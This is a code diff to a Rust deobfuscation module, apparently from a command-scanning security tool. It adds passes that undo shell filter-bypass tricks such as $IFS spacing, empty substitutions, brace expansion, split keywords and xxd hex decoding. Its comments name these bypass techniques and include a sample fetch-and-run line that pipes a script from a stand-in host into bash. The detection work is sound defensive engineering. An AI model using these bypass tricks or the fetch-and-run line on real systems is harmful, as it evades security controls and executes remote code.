@@ -123,15 +123,258 @@ fn pass_strip_escapes(
     signals: &mut Vec<ObfuscationKind>,
     max_len: usize,
 ) -> String {
-    let s1 = strip_ps_backticks(input, signals);
+    let s0 = strip_posix_backslash_newlines(input, signals);
+    let s1 = strip_ps_backticks(&s0, signals);
     let s2 = strip_cmd_carets(&s1, signals);
     let s3 = strip_posix_empty_quotes(&s2, signals);
     let s4 = strip_posix_backslashes(&s3, signals);
-    if s4.len() > max_len {
-        truncate_utf8(&s4, max_len).0.to_string()
+    let s5 = strip_posix_waf_splits(&s4, signals);
+    if s5.len() > max_len {
+        truncate_utf8(&s5, max_len).0.to_string()
     } else {
-        s4
+        s5
     }
+}
+
+/// Joins mid-word POSIX backslash-newline splits (`cu\\\nrl` -> `curl`, `s\\\nh` -> `sh`) when
+/// the joined token forms a shell/download keyword, leaving Windows paths (`C:\dir\`) untouched.
+fn strip_posix_backslash_newlines(input: &str, signals: &mut Vec<ObfuscationKind>) -> String {
+    if !input.contains("\\\n") && !input.contains("\\\r\n") {
+        return input.to_string();
+    }
+    let bytes = input.as_bytes();
+    let n = bytes.len();
+    let mut out = String::with_capacity(n);
+    let mut i = 0;
+    let mut joined_any = false;
+    while i < n {
+        if bytes[i] == b'\\' {
+            let nl_len = if i + 1 < n && bytes[i + 1] == b'\n' {
+                Some(2)
+            } else if i + 2 < n && bytes[i + 1] == b'\r' && bytes[i + 2] == b'\n' {
+                Some(3)
+            } else {
+                None
+            };
+            if let Some(skip) = nl_len {
+                let after_nl = i + skip;
+                if i > 0
+                    && after_nl < n
+                    && bytes[i - 1].is_ascii_alphabetic()
+                    && bytes[after_nl].is_ascii_alphabetic()
+                {
+                    let mut left = i;
+                    while left > 0 && bytes[left - 1].is_ascii_alphabetic() {
+                        left -= 1;
+                    }
+                    // Don't touch Windows paths like `C:\foo\`
+                    let preceded_by_path_sep =
+                        left > 0 && matches!(bytes[left - 1], b'\\' | b':');
+                    if !preceded_by_path_sep {
+                        let mut right = after_nl;
+                        while right < n && bytes[right].is_ascii_alphabetic() {
+                            right += 1;
+                        }
+                        let mut candidate = String::with_capacity((i - left) + (right - after_nl));
+                        candidate.push_str(&input[left..i]);
+                        candidate.push_str(&input[after_nl..right]);
+                        let low = candidate.to_ascii_lowercase();
+                        if POSIX_OBFUSCATED_KEYWORDS.contains(&low.as_str()) {
+                            joined_any = true;
+                            i = after_nl;
+                            continue;
+                        }
+                    }
+                }
+            }
+        }
+        let ch = input[i..].chars().next().unwrap();
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    if joined_any {
+        push_unique(signals, ObfuscationKind::QuoteOrBackslashSplit);
+    }
+    out
+}
+
+/// Unfolds classic POSIX WAF bypass splits in linear time:
+/// - `$IFS` / `${IFS}` (with optional trailing `$9`) -> space
+/// - empty command substitution (`c$()url`, ``c``url``) -> stripped
+/// - empty/positional variable splitting inside words (`c$@url`, `c$*url`, `c$9url`, `c${x}u${y}rl`)
+/// - single-level Bash brace command expansion (`{curl,-s,http://...}`, `{bash,}`)
+fn strip_posix_waf_splits(input: &str, signals: &mut Vec<ObfuscationKind>) -> String {
+    if !input.contains('$') && !input.contains("``") && !input.contains('{') {
+        return input.to_string();
+    }
+
+    let mut text = input.to_string();
+    let mut changed = false;
+
+    // 1. `$IFS` / `${IFS}` -> space (plus optional glued `$9` / `$1`)
+    if text.contains("$IFS") || text.contains("${IFS}") {
+        let mut out = String::with_capacity(text.len());
+        let bytes = text.as_bytes();
+        let mut i = 0;
+        while i < bytes.len() {
+            if text[i..].starts_with("${IFS}") {
+                out.push(' ');
+                i += 6;
+                changed = true;
+                if i + 1 < bytes.len() && bytes[i] == b'$' && bytes[i + 1].is_ascii_digit() {
+                    i += 2;
+                }
+                continue;
+            }
+            if text[i..].starts_with("$IFS")
+                && (i + 4 >= bytes.len() || !(bytes[i + 4].is_ascii_alphanumeric() || bytes[i + 4] == b'_'))
+            {
+                out.push(' ');
+                i += 4;
+                changed = true;
+                if i + 1 < bytes.len() && bytes[i] == b'$' && bytes[i + 1].is_ascii_digit() {
+                    i += 2;
+                }
+                continue;
+            }
+            let ch = text[i..].chars().next().unwrap();
+            out.push(ch);
+            i += ch.len_utf8();
+        }
+        text = out;
+    }
+
+    // 2. Empty command substitutions `$()` and `` `` `` adjacent to word characters (preserving ``` fences)
+    if text.contains("$()") || text.contains("``") {
+        let mut out = String::with_capacity(text.len());
+        let bytes = text.as_bytes();
+        let mut i = 0;
+        while i < bytes.len() {
+            if text[i..].starts_with("$()") {
+                let prev_alnum = i > 0 && bytes[i - 1].is_ascii_alphanumeric();
+                let next_alnum = i + 3 < bytes.len() && bytes[i + 3].is_ascii_alphanumeric();
+                if prev_alnum || next_alnum {
+                    changed = true;
+                    i += 3;
+                    continue;
+                }
+            }
+            if text[i..].starts_with("``")
+                && !(i > 0 && bytes[i - 1] == b'`')
+                && !(i + 2 < bytes.len() && bytes[i + 2] == b'`')
+            {
+                let prev_alnum = i > 0 && bytes[i - 1].is_ascii_alphanumeric();
+                let next_alnum = i + 2 < bytes.len() && bytes[i + 2].is_ascii_alphanumeric();
+                if prev_alnum || next_alnum {
+                    changed = true;
+                    i += 2;
+                    continue;
+                }
+            }
+            let ch = text[i..].chars().next().unwrap();
+            out.push(ch);
+            i += ch.len_utf8();
+        }
+        text = out;
+    }
+
+    // 3. Empty/positional variable splitting inside alphabetic words (`c$@url`, `c$*url`, `c$9url`, `c${x}u${y}rl`)
+    if text.contains('$') {
+        let mut out = String::with_capacity(text.len());
+        let bytes = text.as_bytes();
+        let mut i = 0;
+        while i < bytes.len() {
+            if bytes[i].is_ascii_alphabetic() {
+                let start = i;
+                let mut stripped = String::new();
+                let mut had_split_var = false;
+                let mut j = i;
+                while j < bytes.len() {
+                    if bytes[j].is_ascii_alphabetic() {
+                        stripped.push(bytes[j] as char);
+                        j += 1;
+                    } else if bytes[j] == b'$' {
+                        if j + 1 < bytes.len()
+                            && (matches!(bytes[j + 1], b'@' | b'*') || bytes[j + 1].is_ascii_digit())
+                        {
+                            had_split_var = true;
+                            j += 2;
+                        } else if j + 2 < bytes.len() && bytes[j + 1] == b'{' {
+                            if let Some(rel_end) = text[j + 2..].find('}') {
+                                let name = &text[j + 2..j + 2 + rel_end];
+                                if !name.is_empty()
+                                    && name.len() <= 24
+                                    && name.bytes().all(|b| b.is_ascii_alphanumeric() || b == b'_')
+                                {
+                                    had_split_var = true;
+                                    j = j + 2 + rel_end + 1;
+                                    continue;
+                                }
+                            }
+                            break;
+                        } else {
+                            break;
+                        }
+                    } else {
+                        break;
+                    }
+                }
+                if had_split_var
+                    && POSIX_OBFUSCATED_KEYWORDS.contains(&stripped.to_ascii_lowercase().as_str())
+                {
+                    out.push_str(&stripped);
+                    changed = true;
+                    i = j;
+                    continue;
+                }
+                out.push_str(&text[start..j]);
+                i = j;
+                continue;
+            }
+            let ch = text[i..].chars().next().unwrap();
+            out.push(ch);
+            i += ch.len_utf8();
+        }
+        text = out;
+    }
+
+    // 4. Bash brace command expansion: `{curl,-s,http://drop.example/p.sh}|{bash,}`
+    if text.contains('{') && text.contains(',') {
+        let mut out = String::with_capacity(text.len());
+        let bytes = text.as_bytes();
+        let mut i = 0;
+        while i < bytes.len() {
+            if bytes[i] == b'{' && !(i > 0 && bytes[i - 1] == b'$') {
+                if let Some(rel_close) = text[i + 1..].find('}') {
+                    let inner = &text[i + 1..i + 1 + rel_close];
+                    if inner.contains(',')
+                        && !inner.contains('{')
+                        && !inner.contains(char::is_whitespace)
+                    {
+                        let parts: Vec<&str> = inner.split(',').collect();
+                        let first_low = parts[0].to_ascii_lowercase();
+                        if POSIX_OBFUSCATED_KEYWORDS.contains(&first_low.as_str()) {
+                            let expanded: Vec<&str> =
+                                parts.into_iter().filter(|p| !p.is_empty()).collect();
+                            out.push_str(&expanded.join(" "));
+                            changed = true;
+                            i = i + 1 + rel_close + 1;
+                            continue;
+                        }
+                    }
+                }
+            }
+            let ch = text[i..].chars().next().unwrap();
+            out.push(ch);
+            i += ch.len_utf8();
+        }
+        text = out;
+    }
+
+    if changed {
+        push_unique(signals, ObfuscationKind::QuoteOrBackslashSplit);
+    }
+    text
 }
 
 fn is_ps_real_dq_escape(ch: char) -> bool {
@@ -1854,7 +2097,8 @@ fn pass_base64(
     let (s1, enc_seen) = decode_ps_encoded_command(input, signals, decoded_payloads, max_b64_bytes, max_len);
     let s2 = decode_ps_from_base64(&s1, signals, decoded_payloads, max_b64_bytes, max_len);
     let s3 = decode_posix_base64_pipe(&s2, signals, decoded_payloads, max_b64_bytes, max_len);
-    (s3, enc_seen)
+    let s4 = decode_posix_xxd_hex_pipe(&s3, signals, decoded_payloads, max_b64_bytes, max_len);
+    (s4, enc_seen)
 }
 
 fn is_ps_encoded_flag(flag_lower: &str) -> bool {
@@ -2238,6 +2482,154 @@ fn match_base64_decode_cmd(input: &str, start: usize) -> Option<usize> {
     }
 
     if saw_decode_flag { Some(k) } else { None }
+}
+
+/// Decodes `echo <hex> | xxd -r -p` / `printf <hex> | xxd -p -r` / `xxd -r -p <<< <hex>`.
+fn decode_posix_xxd_hex_pipe(
+    input: &str,
+    signals: &mut Vec<ObfuscationKind>,
+    decoded_payloads: &mut Vec<String>,
+    max_bytes: usize,
+    max_len: usize,
+) -> String {
+    let lower = input.to_ascii_lowercase();
+    if !lower.contains("xxd") {
+        return input.to_string();
+    }
+
+    let mut out = String::with_capacity(input.len());
+    let bytes = input.as_bytes();
+    let n = bytes.len();
+    let mut i = 0;
+    let mut found = false;
+
+    while i < n {
+        let kw_len = if starts_with_ignore_ascii_case(&input[i..], "echo") {
+            Some(4)
+        } else if starts_with_ignore_ascii_case(&input[i..], "printf") {
+            Some(6)
+        } else {
+            None
+        };
+        if let Some(klen) = kw_len {
+            let before_ok = i == 0 || !bytes[i - 1].is_ascii_alphanumeric();
+            let after_ok = i + klen < n && bytes[i + klen].is_ascii_whitespace();
+            if before_ok && after_ok {
+                let mut k = i + klen;
+                loop {
+                    while k < n && bytes[k].is_ascii_whitespace() {
+                        k += 1;
+                    }
+                    if k + 2 <= n && bytes[k] == b'-' && bytes[k + 1].is_ascii_alphabetic() {
+                        while k < n && !bytes[k].is_ascii_whitespace() {
+                            k += 1;
+                        }
+                    } else {
+                        break;
+                    }
+                }
+                let hex_parsed = if k < n && (bytes[k] == b'\'' || bytes[k] == b'"') {
+                    read_quoted_literal(input, k)
+                } else {
+                    let start_tok = k;
+                    while k < n && !bytes[k].is_ascii_whitespace() && bytes[k] != b'|' {
+                        k += 1;
+                    }
+                    (k > start_tok).then(|| (input[start_tok..k].to_string(), k))
+                };
+                if let Some((hex_val, after_hex)) = hex_parsed {
+                    let mut p = after_hex;
+                    while p < n && bytes[p].is_ascii_whitespace() {
+                        p += 1;
+                    }
+                    if p < n && bytes[p] == b'|' {
+                        p += 1;
+                        while p < n && bytes[p].is_ascii_whitespace() {
+                            p += 1;
+                        }
+                        if let Some(after_xxd) = match_xxd_revert_cmd(input, p) {
+                            if let Some(decoded) = decode_hex_text(&hex_val, max_bytes) {
+                                if out.len() + decoded.len() <= max_len {
+                                    found = true;
+                                    push_unique(decoded_payloads, decoded.clone());
+                                    out.push_str(&decoded);
+                                    i = after_xxd;
+                                    continue;
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+        }
+        let ch = input[i..].chars().next().unwrap();
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+
+    if found {
+        push_unique(signals, ObfuscationKind::AnsiCQuote);
+    }
+    out
+}
+
+fn match_xxd_revert_cmd(input: &str, start: usize) -> Option<usize> {
+    if !starts_with_ignore_ascii_case(&input[start..], "xxd") {
+        return None;
+    }
+    let bytes = input.as_bytes();
+    let n = bytes.len();
+    let mut k = start + 3;
+    if k < n && bytes[k].is_ascii_alphanumeric() {
+        return None;
+    }
+    let mut saw_r = false;
+    let mut saw_p = false;
+    loop {
+        let save = k;
+        while k < n && bytes[k].is_ascii_whitespace() {
+            k += 1;
+        }
+        if k < n && bytes[k] == b'-' {
+            let fstart = k;
+            while k < n && !bytes[k].is_ascii_whitespace() && bytes[k] != b'|' && bytes[k] != b';' {
+                k += 1;
+            }
+            let flag = &input[fstart..k];
+            if flag == "-r" || flag == "-rp" || flag == "-pr" {
+                saw_r = true;
+            }
+            if flag == "-p" || flag == "-ps" || flag == "-rp" || flag == "-pr" {
+                saw_p = true;
+            }
+        } else {
+            k = save;
+            break;
+        }
+    }
+    (saw_r && saw_p).then_some(k)
+}
+
+fn decode_hex_text(hex: &str, max_bytes: usize) -> Option<String> {
+    let cleaned: String = hex.chars().filter(|c| !c.is_ascii_whitespace()).collect();
+    if cleaned.len() < 16 || !cleaned.len().is_multiple_of(2) || cleaned.len() / 2 > max_bytes {
+        return None;
+    }
+    let mut raw = Vec::with_capacity(cleaned.len() / 2);
+    let b = cleaned.as_bytes();
+    let mut i = 0;
+    while i < b.len() {
+        let hi = (b[i] as char).to_digit(16)?;
+        let lo = (b[i + 1] as char).to_digit(16)?;
+        raw.push(((hi << 4) | lo) as u8);
+        i += 2;
+    }
+    let text = String::from_utf8(raw).ok()?;
+    let printable = text
+        .chars()
+        .filter(|c| c.is_ascii_graphic() || c.is_ascii_whitespace())
+        .count();
+    (printable * 10 >= text.chars().count().max(1) * 8).then_some(text)
 }
 
 // ============================================================================
